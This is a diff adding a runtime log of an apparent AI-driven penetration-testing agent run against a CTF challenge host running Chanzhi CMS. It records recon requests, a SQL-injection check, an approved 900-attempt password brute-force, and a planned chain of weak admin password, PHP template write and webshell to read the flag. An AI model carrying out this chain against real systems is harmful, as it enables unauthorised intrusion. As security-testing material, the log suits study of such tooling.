@@ -1,0 +1,526 @@
+2026-12-07 08:49:05,269 [INFO] runtime_identity port=8012 pid=183068 started_at=2026-12-07 08:49:00 code_fp=01db4b7978720d7b
+INFO:     Started server process [183068]
+INFO:     Waiting for application startup.
+2026-12-07 08:49:12,694 [INFO] 00:49:12 [info     ] python_executor_initialized    audit_enabled=True filesystem_enabled=False modules_count=81 network_enabled=True
+2026-12-07 08:49:13,054 [INFO] 00:49:13 [info     ] terminal_executor_ready        mode=powershell
+2026-12-07 08:49:13,055 [INFO] 00:49:13 [info     ] components_initialized
+
+A module that was compiled using NumPy 1.x cannot be run in
+NumPy 2.5.4 as it may crash. To support both 1.x and 2.x
+versions of NumPy, modules must be compiled with NumPy 2.0.
+Some module may need to rebuild instead e.g. with 'pybind11>=2.12'.
+
+If you are a user of the module, the easiest solution will be to
+downgrade to 'numpy<2' or try to upgrade the affected module.
+We expect that some modules will need time to support NumPy 2.
+
+Traceback (most recent call last):  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\threading.py", line 1009, in _bootstrap
+    self._bootstrap_inner()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\threading.py", line 1052, in _bootstrap_inner
+    self.run()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\threading.py", line 989, in run
+    self._target(*self._args, **self._kwargs)
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\concurrent\futures\thread.py", line 92, in _worker
+    work_item.run()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\concurrent\futures\thread.py", line 58, in run
+    result = self.fn(*self.args, **self.kwargs)
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\capabilities.py", line 112, in probe
+    "knowledge": check_knowledge(),
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\capabilities.py", line 44, in check_knowledge
+    router = KnowledgeRouter()
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 252, in __init__
+    self._keyword_only = not _embeddings_usable(embedding_model)
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 205, in _embeddings_usable
+    return _onnx_embedding_available()
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 196, in _onnx_embedding_available
+    import onnxruntime  # noqa: F401
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\onnxruntime\__init__.py", line 23, in <module>
+    from onnxruntime.capi._pybind_state import ExecutionMode  # noqa: F401
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\onnxruntime\capi\_pybind_state.py", line 32, in <module>
+    from .onnxruntime_pybind11_state import *  # noqa
+Traceback (most recent call last):
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\numpy\core\_multiarray_umath.py", line 46, in __getattr__
+    raise ImportError(msg)
+ImportError: 
+A module that was compiled using NumPy 1.x cannot be run in
+NumPy 2.5.4 as it may crash. To support both 1.x and 2.x
+versions of NumPy, modules must be compiled with NumPy 2.0.
+Some module may need to rebuild instead e.g. with 'pybind11>=2.12'.
+
+If you are a user of the module, the easiest solution will be to
+downgrade to 'numpy<2' or try to upgrade the affected module.
+We expect that some modules will need time to support NumPy 2.
+
+
+2026-12-07 08:49:16,910 [WARNING] 00:49:16 [warning  ] knowledge_embedding_unavailable file=./data/chroma\_keyword_fallback.jsonl mode=keyword_fallback
+2026-12-07 08:49:17,115 [INFO] 00:49:17 [info     ] knowledge_router_initialized   chroma_collections=['experience', 'general', 'task_memory', 'payloads', 'howtohunt', 'wstg', 'hacktricks', 'nuclei'] viking_available=False
+2026-12-07 08:49:17,547 [INFO] 00:49:17 [info     ] capability_report              http=True knowledge=True missing=[] model=deepseek-flash shell=True wordlist=1
+2026-12-07 08:49:17,548 [INFO] 00:49:17 [info     ] deepagent_chat_ready           url=http://localhost:8012
+INFO:     Application startup complete.
+INFO:     Uvicorn running on http://127.0.0.1:8012 (Press CTRL+C to quit)
+INFO:     127.0.0.1:7505 - "WebSocket /ws/s_mx8nrbf1" [accepted]
+INFO:     connection open
+2026-12-07 08:49:19,430 [INFO] 00:49:19 [info     ] ws_connected                   session_id=s_mx8nrbf1
+INFO:     127.0.0.1:48427 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 08:58:27,130 [INFO] 00:58:27 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 08:58:27,213 [INFO] 00:58:27 [info     ] ws_disconnected                session_id=flow1207085825
+INFO:     127.0.0.1:7920 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 08:58:28,600 [INFO] 00:58:28 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 08:58:28,621 [INFO] 00:58:28 [info     ] task_start                     goal='对 http://node4.anna.nssnode.cn:21417/ 做渗透测试，拿到后台 flag（形如 NSSCTF{...}），并给出完整报告。' session_id=flow1207085825
+
+A module that was compiled using NumPy 1.x cannot be run in
+NumPy 2.5.4 as it may crash. To support both 1.x and 2.x
+versions of NumPy, modules must be compiled with NumPy 2.0.
+Some module may need to rebuild instead e.g. with 'pybind11>=2.12'.
+
+If you are a user of the module, the easiest solution will be to
+downgrade to 'numpy<2' or try to upgrade the affected module.
+We expect that some modules will need time to support NumPy 2.
+
+Traceback (most recent call last):  File "<frozen runpy>", line 198, in _run_module_as_main
+  File "<frozen runpy>", line 88, in _run_code
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\chat_server.py", line 4222, in <module>
+    uvicorn.run(
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\uvicorn\main.py", line 621, in run
+    server.run()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\uvicorn\server.py", line 74, in run
+    return asyncio_run(self.serve(sockets=sockets), loop_factory=self.config.get_loop_factory())
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\runners.py", line 194, in run
+    return runner.run(main)
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\runners.py", line 118, in run
+    return self._loop.run_until_complete(task)
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\base_events.py", line 651, in run_until_complete
+    self.run_forever()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\windows_events.py", line 321, in run_forever
+    super().run_forever()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\base_events.py", line 618, in run_forever
+    self._run_once()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\base_events.py", line 1951, in _run_once
+    handle._run()
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\events.py", line 84, in _run
+    self._context.run(self._callback, *self._args)
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\chat_server.py", line 3336, in _run_agent
+    agent = _make_agent(max_iterations=max_iter)
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\chat_server.py", line 884, in _make_agent
+    knowledge_router = _executors["knowledge"]._get_router()
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\mcp\executors\KnowledgeExecutor.py", line 66, in _get_router
+    self._router = KnowledgeRouter(
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 252, in __init__
+    self._keyword_only = not _embeddings_usable(embedding_model)
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 205, in _embeddings_usable
+    return _onnx_embedding_available()
+  File "C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\knowledge\router.py", line 196, in _onnx_embedding_available
+    import onnxruntime  # noqa: F401
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\onnxruntime\__init__.py", line 23, in <module>
+    from onnxruntime.capi._pybind_state import ExecutionMode  # noqa: F401
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\onnxruntime\capi\_pybind_state.py", line 32, in <module>
+    from .onnxruntime_pybind11_state import *  # noqa
+Traceback (most recent call last):
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\site-packages\numpy\core\_multiarray_umath.py", line 46, in __getattr__
+    raise ImportError(msg)
+ImportError: 
+A module that was compiled using NumPy 1.x cannot be run in
+NumPy 2.5.4 as it may crash. To support both 1.x and 2.x
+versions of NumPy, modules must be compiled with NumPy 2.0.
+Some module may need to rebuild instead e.g. with 'pybind11>=2.12'.
+
+If you are a user of the module, the easiest solution will be to
+downgrade to 'numpy<2' or try to upgrade the affected module.
+We expect that some modules will need time to support NumPy 2.
+
+
+2026-12-07 08:58:28,793 [WARNING] 00:58:28 [warning  ] knowledge_embedding_unavailable file=./data/chroma\_keyword_fallback.jsonl mode=keyword_fallback
+2026-12-07 08:58:28,980 [INFO] 00:58:28 [info     ] knowledge_router_initialized   chroma_collections=['experience', 'general', 'task_memory', 'payloads', 'howtohunt', 'wstg', 'hacktricks', 'nuclei'] viking_available=False
+2026-12-07 08:58:28,981 [INFO] 00:58:28 [info     ] knowledge_router_ready         chroma_path=./data/chroma
+2026-12-07 08:58:29,070 [INFO] 00:58:29 [info     ] deep_agent_initialized         max_iterations=5 ste_persistence=True tool_count=31 tool_names=['execute_python', 'execute_shell', 'browser_navigate', 'browser_execute_js', 'browser_get_content', 'browser_screenshot', 'http_request', 'http_fuzz', 'http_history', 'http_history_detail', 'http_surface', 'probe_param', 'verify_session', 'login_session', 'enumerate_actions', 'cred_spray', 'caido_replay', 'flow_query', 'response_diff', 'skill_get', 'confirm_file_read', 'confirm_sqli', 'confirm_idor', 'confirm_upload', 'framework_probe', 'webshell_exec', 'filter_profile', 'known_chain', 'knowledge_search', 'knowledge_get_detail', 'knowledge_save']
+2026-12-07 08:58:29,381 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,383 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,411 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__probe_8988dc4fc0 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,495 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/js/chanzhi.all.js?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,518 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,607 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__probe_23075 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,616 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,692 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__probe_df2857f615 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,693 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/js/chanzhi.all.ie8.js?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,743 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/js/chanzhi.all.ie9.js?v=7.7 "HTTP/1.1 200 OK"
+2026-12-07 08:58:29,856 [INFO] 00:58:29 [info     ] js_intel_extracted             endpoints=23 params=19 secrets=1 versions=2
+2026-12-07 08:58:30,615 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 08:58:30,874 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:30,919 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__dsec_69f2f790__ "HTTP/1.1 200 OK"
+2026-12-07 08:58:30,985 [INFO] 00:58:30 [info     ] framework_probe_done           forbidden=0 hits=0 products=[] soft404=20786 target=http://node4.anna.nssnode.cn:21417/ tried=0
+2026-12-07 08:58:30,986 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin/index.php "HTTP/1.1 404 Not Found"
+2026-12-07 08:58:31,071 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin/login.php "HTTP/1.1 404 Not Found"
+2026-12-07 08:58:31,401 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=article&f=index "HTTP/1.1 302 Moved Temporarily"
+2026-12-07 08:58:32,149 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/manage/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:32,406 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=article&f=browse&category=1 "HTTP/1.1 200 OK"
+2026-12-07 08:58:32,730 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=book&f=index "HTTP/1.1 302 Moved Temporarily"
+2026-12-07 08:58:32,813 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=book&f=browse&nodeID=1 "HTTP/1.1 302 Moved Temporarily"
+2026-12-07 08:58:32,820 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/console/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:32,881 [WARNING] 00:58:32 [warning  ] nuclei_prescan_failed          rc=1 url=http://node4.anna.nssnode.cn:21417/
+2026-12-07 08:58:32,883 [WARNING] 00:58:32 [warning  ] httpx_prescan_failed           rc=1 url=http://node4.anna.nssnode.cn:21417/
+2026-12-07 08:58:32,884 [WARNING] 00:58:32 [warning  ] ffuf_seeds_parse_failed        error='Expecting value: line 1 column 1 (char 0)'
+2026-12-07 08:58:33,037 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=book&f=read&articleID=2 "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,039 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/login "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,172 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/login.php "HTTP/1.1 404 Not Found"
+2026-12-07 08:58:33,198 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=company&f=index "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,297 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/wp-login.php "HTTP/1.1 404 Not Found"
+2026-12-07 08:58:33,374 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=download&f=index "HTTP/1.1 404 not found"
+2026-12-07 08:58:33,575 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=dynamic&f=index "HTTP/1.1 404 not found"
+2026-12-07 08:58:33,579 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/administrator/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,749 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=en&f=index "HTTP/1.1 404 not found"
+2026-12-07 08:58:33,815 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/system/ "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,877 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=forum&f=index "HTTP/1.1 200 OK"
+2026-12-07 08:58:33,879 [INFO] 00:58:33 [info     ] surface_inventory_done         chars=983
+2026-12-07 08:58:34,016 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=admin&f=login "HTTP/1.1 200 OK"
+2026-12-07 08:58:34,017 [INFO] 00:58:34 [info     ] admin_probe_done               base=http://node4.anna.nssnode.cn:21417 count=8 urls=['http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login&referer=L2FkbWluLnBocA==', 'http://node4.anna.nssnode.cn:21417/admin/', 'http://node4.anna.nssnode.cn:21417/manage/', 'http://node4.anna.nssnode.cn:21417/console/', 'http://node4.anna.nssnode.cn:21417/login', 'http://node4.anna.nssnode.cn:21417/administrator/']
+2026-12-07 08:58:40,845 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/robots.txt "HTTP/1.1 200 OK"
+2026-12-07 08:58:40,883 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/data "HTTP/1.1 301 Moved Permanently"
+2026-12-07 08:59:35,907 [INFO] 00:59:35 [info     ] prescan_wave1_counts           admin=8 caido=0 dirsearch=2 ffuf=0 framework=0 gau=0 httpx=0 js=28 katana=0 naabu=0 nuclei=0 passive=0 subfinder=0 surface=1
+2026-12-07 09:00:03,818 [INFO] 01:00:03 [info     ] planner_start                  round=1
+2026-12-07 09:00:03,829 [INFO] 01:00:03 [info     ] planner_surface_facts          forms=1 real=7 round=0 routes=36 soft=0
+2026-12-07 09:00:03,833 [INFO] 01:00:03 [info     ] threat_model_seeded_late       entry_points=24 round=0
+2026-12-07 09:00:05,373 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:00:06,003 [INFO] 01:00:06 [info     ] llm_usage                      cache_hit_tok=0 fast=True head='分析以下目标，判断是否需要排除任何测试方向。 目标: 对 http://' in_tok=114 model=deepseek-flash out_tok=1 prompt_chars=220 reasoning_tok=0 resp_chars=2
+2026-12-07 09:00:07,253 [INFO] 01:00:07 [info     ] cross_session_loaded           experiences=7 queries=['node4.anna.nssnode.cn', 'node', '对 http://node4.anna.nssnode.cn:21417/ 做渗透测试，拿到后台 flag（形如 NSSCTF{...}），并给出完整报告。'] vulns=3
+2026-12-07 09:00:07,696 [INFO] 01:00:07 [info     ] skill_blocks_injected          blocks=['web-logic-auth.md#sec15', 'web-logic-auth.md#sec23', 'web-logic-auth.md#sec24'] round=0
+2026-12-07 09:00:07,804 [INFO] 01:00:07 [info     ] planner_skills_hint            chars=175 hits=['enumerate-actions']
+2026-12-07 09:00:07,805 [INFO] 01:00:07 [info     ] planner_hint_sizes             bootstrap=2305 consent=288 domain=119 js_intel=1100 kb_payloads=532 scan_seeds=3739 scenario_catalog=486 scenario_payload=783 scenario_recognition=2194 scope=305 skill_payloads=926 skills=175 surface_facts=2800 surface_skeleton=487 threat_model=683
+2026-12-07 09:00:07,805 [INFO] 01:00:07 [info     ] planner_hints_budget           after=13983 before=16922 budget=14000 dropped=['skill_payloads', 'kb_payloads', 'domain', 'scenario_catalog'] expanded=False trimmed=['scenario_recognition']
+2026-12-07 09:00:09,230 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:00:25,905 [INFO] 01:00:25 [info     ] llm_usage                      cache_hit_tok=256 fast=False head='你是一名安全评估工程师，对授权目标执行安全合规性检查。全程只输出 JSO' in_tok=13502 model=deepseek-flash out_tok=3822 prompt_chars=29973 reasoning_tok=0 resp_chars=9909
+2026-12-07 09:00:25,915 [INFO] 01:00:25 [info     ] cred_probe_injected            max_attempts=900 mode=large product= target=http://node4.anna.nssnode.cn:21417/index.php/user-login.html
+2026-12-07 09:00:25,918 [INFO] 01:00:25 [info     ] target_brief_updated           chain='后台入口确认 → 默认口令/弱口令拿 admin → 模板编辑写 PHP → webshell 读 flag' product='chanzhi (蝉知企业门户)' status=blocked_by_prereq version=7.7
+2026-12-07 09:00:25,919 [INFO] 01:00:25 [info     ] consent_question_created       cap=900 count=2 klass=brute qid=Q1
+2026-12-07 09:00:25,920 [WARNING] 01:00:25 [warning  ] consent_required               classes=['brute'] kept=7 qids=['Q1'] round=1
+2026-12-07 09:00:25,922 [INFO] 01:00:25 [info     ] scenarios_applied              downgraded=0 fallback=0 llm=4 round=1 total=4
+2026-12-07 09:00:25,937 [INFO] 01:00:25 [info     ] chains_applied                 accepted=1 deferred=0 downgraded=1 product='chanzhi (蝉知企业门户)' rejected=0 round=1 total=3
+2026-12-07 09:00:25,939 [INFO] 01:00:25 [info     ] questions_fallback             added=1 pending=2 round=1
+2026-12-07 09:00:25,940 [INFO] 01:00:25 [info     ] skill_block_usage              blocks=['web-logic-auth.md#sec15', 'web-logic-auth.md#sec23', 'web-logic-auth.md#sec24'] hit_rate=0.0 injected=3 total_injected=3 total_used=0 used=0
+2026-12-07 09:00:25,941 [INFO] 01:00:25 [info     ] plan_total_rounds_set          total=5
+2026-12-07 09:00:25,942 [INFO] 01:00:25 [info     ] threat_model_seeded            merged=24 seeded=24
+2026-12-07 09:00:25,943 [INFO] 01:00:25 [info     ] threat_model_stored            assets=4 entry_points=24
+2026-12-07 09:00:25,946 [INFO] 01:00:25 [info     ] test_plan_updated              cases=18 directions=7 round=1
+2026-12-07 09:00:25,987 [INFO] 01:00:25 [info     ] questions_sent                 ids=['Q1', 'Q2'] session_id=flow1207085825
+2026-12-07 09:00:25,990 [INFO] 01:00:25 [info     ] executor_start                 task_count=7
+2026-12-07 09:00:25,993 [INFO] 01:00:25 [info     ] executor_focus                 blocked_at=管理员会话 blocked_satisfied=False chain_id=chain-1 chain_name=chain-1 exhausted=False next_kind=other next_node=后台登录入口 over_budget=False progress=0.0 round=0 round_budget=3 rounds_spent=0 score=0.0 stuck_rounds=0 tried_already=False
+2026-12-07 09:00:25,993 [INFO] 01:00:25 [info     ] focus_gate_disabled_no_focus_task next_node=后台登录入口 round=0 tasks=7
+2026-12-07 09:00:26,011 [INFO] 01:00:26 [info     ] raw_output_saved               chars=1471 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\known_chain_1796605226009_e5a26985.json tool=known_chain truncated=False
+2026-12-07 09:00:26,012 [INFO] 01:00:26 [info     ] Tool executed successfully     execution_time=0.005017518997192383 tool=known_chain
+2026-12-07 09:00:26,012 [INFO] 01:00:26 [info     ] known_chains_captured          added=5
+2026-12-07 09:00:26,252 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:00:26,264 [INFO] 01:00:26 [info     ] raw_output_saved               chars=9903 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605226263_2fc49f96.json tool=http_request truncated=False
+2026-12-07 09:00:26,264 [INFO] 01:00:26 [info     ] Tool executed successfully     execution_time=0.2608664035797119 tool=http_request
+2026-12-07 09:00:26,433 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php/search/ "HTTP/1.1 200 OK"
+2026-12-07 09:00:26,442 [WARNING] 01:00:26 [warning  ] confirm_blocked                kind=SQL注入 reason=login_page status=200 url=http://node4.anna.nssnode.cn:21417/index.php/search/
+2026-12-07 09:00:26,442 [INFO] 01:00:26 [info     ] confirm_done                   param=words precondition=login_page url=http://node4.anna.nssnode.cn:21417/index.php/search/ verdict=inconclusive vuln_type=SQL注入
+2026-12-07 09:00:26,446 [INFO] 01:00:26 [info     ] raw_output_saved               chars=707 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\confirm_sqli_1796605226444_90860920.json tool=confirm_sqli truncated=False
+2026-12-07 09:00:26,446 [INFO] 01:00:26 [info     ] Tool executed successfully     execution_time=0.43205785751342773 tool=confirm_sqli
+2026-12-07 09:00:26,454 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php "HTTP/1.1 200 OK"
+INFO:     127.0.0.1:9572 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:00:26,661 [INFO] 01:00:26 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:00:26,685 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_769252_0 "HTTP/1.1 200 OK"
+2026-12-07 09:00:26,843 [INFO] 01:00:26 [info     ] ws_disconnected                session_id=flow1207085825
+INFO:     127.0.0.1:63719 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:00:27,641 [INFO] 01:00:27 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:00:27,801 [INFO] 01:00:27 [info     ] ws_disconnected                session_id=flow1207085825
+2026-12-07 09:00:27,802 [ERROR] Exception in callback _ProactorBasePipeTransport._call_connection_lost(None)
+handle: <Handle _ProactorBasePipeTransport._call_connection_lost(None)>
+Traceback (most recent call last):
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\events.py", line 84, in _run
+    self._context.run(self._callback, *self._args)
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\proactor_events.py", line 165, in _call_connection_lost
+    self._sock.shutdown(socket.SHUT_RDWR)
+ConnectionResetError: [WinError 10054] 远程主机强迫关闭了一个现有的连接。
+2026-12-07 09:00:27,993 [INFO] 01:00:27 [info     ] consent_answer_recorded        cap=900 klass=brute qid=Q1 session_id=flow1207085825 status=approved
+2026-12-07 09:00:27,998 [INFO] 01:00:27 [info     ] answer_injected                qid=Q1 session_id=flow1207085825
+2026-12-07 09:00:27,999 [INFO] 01:00:27 [info     ] consent_answer_deferred        qid=Q1 session_id=flow1207085825
+INFO:     127.0.0.1:49038 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:00:30,019 [INFO] 01:00:30 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:00:30,183 [INFO] 01:00:30 [info     ] ws_disconnected                session_id=flow1207085825
+2026-12-07 09:00:30,183 [ERROR] Exception in callback _ProactorBasePipeTransport._call_connection_lost(None)
+handle: <Handle _ProactorBasePipeTransport._call_connection_lost(None)>
+Traceback (most recent call last):
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\events.py", line 84, in _run
+    self._context.run(self._callback, *self._args)
+  File "C:\Users\杨宇豪\AppData\Local\Programs\Python\Python312\Lib\asyncio\proactor_events.py", line 165, in _call_connection_lost
+    self._sock.shutdown(socket.SHUT_RDWR)
+ConnectionResetError: [WinError 10054] 远程主机强迫关闭了一个现有的连接。
+2026-12-07 09:00:30,357 [INFO] 01:00:30 [info     ] answer_facts_extracted         cookies=0 cookies_injected=0 credentials=1 params=0 qid=Q2 session_id=flow1207085825 urls=0
+2026-12-07 09:00:30,358 [INFO] 01:00:30 [info     ] answer_injected                qid=Q2 session_id=flow1207085825
+2026-12-07 09:00:34,003 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/__surface_probe_769252_1 "HTTP/1.1 200 OK"
+2026-12-07 09:00:34,210 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=user&f=login "HTTP/1.1 200 OK"
+2026-12-07 09:00:34,213 [INFO] 01:00:34 [info     ] raw_output_saved               chars=1249 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_surface_1796605234212_e8df27a0.json tool=http_surface truncated=False
+2026-12-07 09:00:34,214 [INFO] 01:00:34 [info     ] Tool executed successfully     execution_time=7.939714193344116 tool=http_surface
+2026-12-07 09:00:34,553 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=message&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:00:34,558 [INFO] 01:00:34 [info     ] raw_output_saved               chars=9765 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605234558_d838d917.json tool=http_request truncated=False
+2026-12-07 09:00:34,559 [INFO] 01:00:34 [info     ] Tool executed successfully     execution_time=0.34511470794677734 tool=http_request
+2026-12-07 09:00:34,696 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/data/ "HTTP/1.1 200 OK"
+2026-12-07 09:00:34,703 [INFO] 01:00:34 [info     ] raw_output_saved               chars=1032 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605234701_47cf9c53.json tool=http_request truncated=False
+2026-12-07 09:00:34,703 [INFO] 01:00:34 [info     ] Tool executed successfully     execution_time=0.13967585563659668 tool=http_request
+2026-12-07 09:00:34,951 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php?m=user&f=register "HTTP/1.1 200 OK"
+2026-12-07 09:00:34,957 [INFO] 01:00:34 [info     ] raw_output_saved               chars=9759 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\http_request_1796605234956_3e3a477b.json tool=http_request truncated=False
+2026-12-07 09:00:34,957 [INFO] 01:00:34 [info     ] Tool executed successfully     execution_time=0.2512052059173584 tool=http_request
+2026-12-07 09:00:34,962 [INFO] 01:00:34 [info     ] executor_lanes_done            lanes={'http': 5, 'stateless': 1, 'stateful': 1} wave_size=7
